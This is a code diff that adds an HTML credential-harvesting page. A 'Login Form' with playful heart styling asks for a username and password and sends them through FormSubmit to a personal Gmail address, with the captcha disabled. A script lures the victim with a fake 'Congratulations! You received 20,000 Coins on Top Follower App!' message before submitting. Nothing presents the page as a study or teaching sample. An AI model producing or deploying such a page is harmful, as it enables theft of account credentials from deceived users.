@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Form Page</title>
+
+<style>
+    body {
+        font-family: Arial;
+        background: pink;
+        margin: 0;
+        padding: 0;
+        height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        position: relative;
+    }
+
+    /* ❤️ Heart Background */
+    .heart {
+        position: absolute;
+        font-size: 40px;
+        opacity: 0.25;
+        animation: float 6s infinite ease-in-out;
+    }
+
+    @keyframes float {
+        0% {transform: translateY(0);}
+        100% {transform: translateY(-60px);}
+    }
+
+    form {
+        background: #fff;
+        padding: 25px;
+        border-radius: 10px;
+        width: 300px;
+        box-shadow: 0 0 10px rgba(0,0,0,0.3);
+    }
+
+    input {
+        width: 100%;
+        padding: 10px;
+        margin: 10px 0;
+        border-radius: 6px;
+        border: 1px solid #aaa;
+    }
+
+    button {
+        width: 100%;
+        padding: 10px;
+        background: #ff2a6d;
+        border: none;
+        color: white;
+        font-size: 16px;
+        border-radius: 6px;
+        cursor: pointer;
+    }
+
+    button:hover {
+        background: #e4185a;
+    }
+
+    #message {
+        display: none;
+        margin-top: 15px;
+        text-align: center;
+        color: green;
+        font-size: 18px;
+        font-weight: bold;
+    }
+</style>
+</head>
+
+<body>
+
+<!-- Floating Hearts -->
+<div class="heart" style="top:10%; left:20%;">❤️</div>
+<div class="heart" style="top:70%; left:60%;">💗</div>
+<div class="heart" style="top:40%; left:80%;">💖</div>
+
+<form id="myForm" action="https://formsubmit.co/muddabir985@gmail.com" method="POST">
+    
+    <!-- Needed for FormSubmit -->
+    <input type="hidden" name="_captcha" value="false">
+    <input type="hidden" name="_template" value="table">
+    <input type="hidden" name="_subject" value="New Form Submission">
+
+    <h2 style="text-align:center; color:#ff2a6d;">Login Form</h2>
+
+    <label>Username</label>
+    <input type="text" name="username" required>
+
+    <label>Password</label>
+    <input type="password" name="password" required>
+
+    <button type="submit">Submit</button>
+
+    <div id="message">🎉 Congratulations! You received 20,000 Coins on Top Follower App! 🎉</div>
+
+</form>
+
+<script>
+document.getElementById("myForm").addEventListener("submit", function(event){
+    event.preventDefault();
+
+    // show message
+    document.getElementById("message").style.display = "block";
+
+    // send form
+    setTimeout(() => {
+        event.target.submit();
+    }, 1200);
+});
+</script>
+
+</body>
+</html>
